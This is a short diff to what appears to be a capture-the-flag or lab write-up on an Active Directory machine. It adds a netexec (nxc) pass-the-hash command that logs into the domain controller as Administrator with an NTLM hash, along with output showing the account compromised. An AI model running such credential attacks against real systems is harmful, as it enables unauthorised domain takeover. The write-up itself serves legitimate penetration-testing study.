@@ -1049,3 +1049,11 @@ BACKUP_O... 10.0.0.4        445    DC01             [*] Successfully deleted dum
 
 Now using the creds i can simply exploit backup perms using the nxc module
 
+```python
+❯❯❯ nxc smb dc01.gearvault.local -u Administrator -H 'dd8b98b5c8b8465dcee4360c9581aca9'
+SMB         10.0.0.4        445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:gearvault.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\Administrator:dd8b98b5c8b8465dcee4360c9581aca9 (Pwn3d!)
+```
+
+Administrator now compromised!
+
